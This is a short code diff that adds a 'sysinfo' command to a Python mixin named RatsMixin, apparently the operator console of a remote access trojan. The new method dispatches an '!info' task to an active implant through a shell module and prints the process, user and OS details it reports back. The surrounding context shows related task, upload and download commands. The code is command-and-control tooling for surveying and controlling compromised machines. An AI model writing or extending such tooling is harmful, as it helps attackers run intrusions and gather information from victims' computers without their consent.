@@ -625,6 +625,22 @@ class RatsMixin:
         if task_id:
             ok(f"Die task queued  ({grey(task_id)})")
 
+    # ── sysinfo ───────────────────────────────────────────────────────────────
+
+    def do_sysinfo(self, arg):
+        """sysinfo  —  Dump process/user/OS info from active rat (PEB/env/NT native)"""
+        if not self._need_rat(): return
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_shell_module(s, url)
+        if not module_id: return
+        info("Querying sysinfo …")
+        output = self._dispatch_and_wait(s, url, module_id, "!info", timeout=30)
+        if output is not None:
+            print_output(output)
+        else:
+            warn("Timed out waiting for sysinfo response")
+
     # ── upload ────────────────────────────────────────────────────────────────
 
     def do_download(self, arg):
